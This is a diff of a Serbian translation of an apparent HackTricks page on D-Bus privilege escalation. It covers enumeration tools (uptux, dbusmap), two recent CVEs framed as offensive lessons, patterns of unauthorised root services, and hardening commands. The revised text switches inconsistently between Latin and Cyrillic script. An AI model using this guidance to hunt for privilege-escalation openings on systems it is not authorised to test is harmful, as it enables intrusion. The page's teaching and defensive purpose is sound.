-* Alat označava nezaštićena well-known imena znakom `!`, odmah otkrivajući servise koje možete *preuzeti* ili pozive metoda dostupne iz neprivilegovane ljuske.
+* Alat označava nezaštićena dobro poznata imena znakom `!`, čime odmah otkriva servise koje možete *preuzeti* ili pozive metoda dostupne iz neprivilegovane ljuske.
 
 ### uptux.py
 * Autor: @initstring – [https://github.com/initstring/uptux](https://github.com/initstring/uptux)<sup>[[6]](#references)</sup>
-* Skripta koja koristi samo Python i traži *upisive* putanje u systemd jedinicama **i** previše permisivne D-Bus policy fajlove (npr. `send_destination="*"`).<sup>[[6]](#references)</sup>
+* Skripta napisana isključivo u Pythonu koja traži *upisive* putanje u systemd jedinicama **i** previše permisivnim datotekama D-Bus pravila (npr. `send_destination="*"`).<sup>[[6]](#references)</sup>
 * Brza upotreba:
   ```bash
   python3 uptux.py -n          # run all checks but don’t write a log file
   python3 uptux.py -d          # enable verbose debug output
   ```
-* D-Bus modul pretražuje direktorijume navedene u nastavku i ističe svaki servis koji običan korisnik može da spoof-uje ili hijack-uje:
+* D-Bus modul pretražuje direktorijume navedene u nastavku i ističe servise koje običan korisnik može da lažira ili otme:
   * `/etc/dbus-1/system.d/` i `/usr/share/dbus-1/system.d/`
-  * `/etc/dbus-1/system-local.d/` (vendor overrides)
+  * `/etc/dbus-1/system-local.d/` (zamene dobavljača)
 
 ---
 
-## Zapažene D-Bus ranjivosti za eskalaciju privilegija (2024-2025)
+## <span class="translation-source-anchor" id="notable-d-bus-privilege-escalation-bugs-2024-2025"></span>Značajne D-Bus greške koje omogućavaju eskalaciju privilegija (2024–2025)
 
-Praćenje nedavno objavljenih CVE-ova pomaže u uočavanju sličnih nesigurnih obrazaca u prilagođenom kodu. Dva dobra novija primera su:<sup>[[2]](#references)[[3]](#references)</sup>
+Praćenje nedavno objavljenih CVE-ova pomaže u uočavanju sličnih nebezbednih obrazaca u prilagođenom kodu. Dva dobra skorašnja primera su:<sup>[[2]](#references)[[3]](#references)</sup>
 
-| Godina | CVE | Komponenta | Osnovni uzrok | Ofanzivna pouka |
+| Godina | CVE | Komponenta | Основни узрок | Pouka za ofanzivnu bezbednost |
 |------|-----|-----------|------------|------------------|
-| 2024 | CVE-2024-45752 | `logiops` ≤ 0.3.4 (`logid`) | Servis koji radi kao root izložio je D-Bus interfejs koji neprivilegovani korisnici mogu ponovo da konfigurišu, uključujući učitavanje ponašanja makroa pod kontrolom napadača. | Ako daemon izlaže **upravljanje uređajima/profilima/konfiguracijom** na system bus-u, tretirajte upisivu konfiguraciju i funkcije makroa kao primitive za izvršavanje koda, a ne samo kao „podešavanja“. |
-| 2025 | CVE-2025-23222 | Deepin `dde-api-proxy` ≤ 1.0.19 | Kompatibilnosni proxy koji radi kao root prosleđivao je zahteve pozadinskim servisima, a pritom nije sačuvao bezbednosni kontekst prvobitnog pozivaoca, pa su pozadinski servisi verovali da je proxy UID 0. | Tretirajte D-Bus servise tipa **proxy / bridge / compatibility** kao zasebnu klasu ranjivosti: ako prosleđuju privilegovane pozive, proverite kako UID pozivaoca i Polkit kontekst stižu do pozadinskog servisa. |
+| 2024 | CVE-2024-45752 | `logiops` ≤ 0.3.4 (`logid`) | Услуга која је радила са привилегијама root-а излагала је D-Bus интерфејс који су непривилеговани корисници могли поново да конфигуришу, укључујући и учитавање понашања макроа под контролом нападача. | Ако демон излаже **управљање уређајима/профилима/конфигурацијом** преко системске магистрале, третирајте конфигурацију која може да се мења и функције макроа као примитиве за извршавање кода, а не само као „подешавања“. |
+| 2025 | CVE-2025-23222 | Deepin `dde-api-proxy` ≤ 1.0.19 | Прокси за компатибилност који је радио са привилегијама root-а прослеђивао је захтеве позадинским услугама не чувајући безбедносни контекст првобитног позиваоца, па су позадинске услуге веровале проксију као кориснику са UID-ом 0. | Третирајте D-Bus услуге **проксија / моста / за компатибилност** као посебну класу грешака: ако прослеђују привилеговане позиве, проверите како се UID позиваоца и Polkit контекст преносе до позадинске услуге. |
 
-Obratite pažnju na sledeće obrasce:
-1. Servis radi **kao root na system bus-u**.
-2. Ili **ne postoji provera autorizacije**, ili se provera vrši nad **pogrešnim subjektom**.
-3. Dostupna metoda na kraju menja stanje sistema: instaliranje paketa, izmene korisnika/grupa, konfiguraciju bootloader-a, ažuriranje profila uređaja, upisivanje datoteka ili direktno izvršavanje komandi.
+Обратите пажњу на следеће обрасце:
+1. Услуга ради **са привилегијама root-а на системској магистрали**.
+2. Или **нема провере овлашћења**, или се провера врши над **погрешним субјектом**.
+3. Доступни метод на крају мења стање система: инсталирање пакета, измене корисника/група, конфигурација покретачког програма, ажурирање профила уређаја, уписивање датотека или директно извршавање команди.
 
-Koristite `dbusmap --enable-probes` ili ručni `busctl call` da potvrdite da li je metoda dostupna, a zatim pregledajte XML smernica servisa i Polkit akcije da biste utvrdili **koji subjekt** se zaista autorizuje.
+Користите `dbusmap --enable-probes` или ручно покрените `busctl call` да бисте потврдили да ли је метод доступан, а затим прегледајте XML смернице услуге и Polkit радње да бисте утврдили **који субјекат** заправо подлеже провери овлашћења.
 
 ---
 
-## Brze preporuke za hardening i detekciju
+## <span class="translation-source-anchor" id="hardening--detection-quick-wins"></span>Брзе мере за ојачавање безбедности и откривање
 
-* Pretražite smernice sa world-writable dozvolama ili otvorene za *send/receive*:
+* Потражите смернице које дозвољавају писање свим корисницима или имају отворене дозволе за *слање/пријем*:
   ```bash
   grep -R --color -nE '<allow (own|send_destination|receive_sender)="[^"]*"' /etc/dbus-1/system.d /usr/share/dbus-1/system.d
   ```
-* Zahtevajte Polkit za opasne metode – čak i *root* proxy-ji treba da proslede PID *caller*-a funkciji `polkit_authority_check_authorization_sync()`, a ne svoj.
-* Oduzmite privilegije dugotrajno aktivnim pomoćnim procesima (koristite `sd_pid_get_owner_uid()` da biste promenili namespace-ove nakon povezivanja na bus).
-* Ako ne možete da uklonite servis, barem ga ograničite na namensku Unix grupu i ograničite pristup u njegovoj XML politici.
-* Blue-team: snimite system bus pomoću komande `busctl capture > /var/log/dbus_$(date +%F).pcapng` i uvezite snimak u Wireshark radi otkrivanja anomalija.
+* Захтевајте Polkit за опасне методе – чак и проксији који раде као *root* треба да проследе PID *позиваоца* функцији `polkit_authority_check_authorization_sync()`, уместо сопственог PID-а.
+* Укините привилегије дуготрајним помоћним процесима (користите `sd_pid_get_owner_uid()` да бисте променили просторе имена након повезивања са магистралом).
+* Ако не можете да уклоните услугу, бар је *ограничите* на наменску Unix групу и ограничите приступ у њеној XML смерници.
+* Плави тим: снимите системску магистралу помоћу `busctl capture > /var/log/dbus_$(date +%F).pcapng` и увезите снимак у Wireshark ради откривања аномалија.
 
 ---
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [USBCreator D-Bus eskalacija privilegija u Ubuntu Desktop-u](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/)
-- [2] [CVE-2024-45752: D-Bus servis omogućava svakom neprivilegovanom korisniku da menja konfiguraciju](https://github.com/PixlOne/logiops/issues/473)
-- [3] [dde-api-proxy: Zaobilaženje autentifikacije u Deepin D-Bus proxy servisu (CVE-2025-23222)](https://security.opensuse.org/2025/01/24/dde-api-proxy-privilege-escalation.html)
-- [4] [D-Bus – Wikipedia](https://en.wikipedia.org/wiki/D-Bus)
-- [5] [taviso/dbusmap – „Nmap za D-Bus“](https://github.com/taviso/dbusmap)
+- [1] [Ескалација привилегија у USBCreator-у преко D-Bus-а у Ubuntu Desktop-у](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/)
+- [2] [CVE-2024-45752: D-Bus услуга дозвољава конфигурисање било ком непривилегованом кориснику](https://github.com/PixlOne/logiops/issues/473)
+- [3] [dde-api-proxy: заобилажење аутентификације у Deepin D-Bus прокси услузи (CVE-2025-23222)](https://security.opensuse.org/2025/01/24/dde-api-proxy-privilege-escalation.html)
+- [4] [D-Bus – Википедија](https://en.wikipedia.org/wiki/D-Bus)
+- [5] [taviso/dbusmap – „Nmap за D-Bus“](https://github.com/taviso/dbusmap)
 - [6] [initstring/uptux](https://github.com/initstring/uptux)
-- [7] [dbus.freedesktop.org – D-Bus dokumentacija](http://dbus.freedesktop.org/doc/dbus-specification.html)
+- [7] [dbus.freedesktop.org - D-Bus документација](http://dbus.freedesktop.org/doc/dbus-specification.html)
 
 {{#include ../../banners/hacktricks-training.md}}
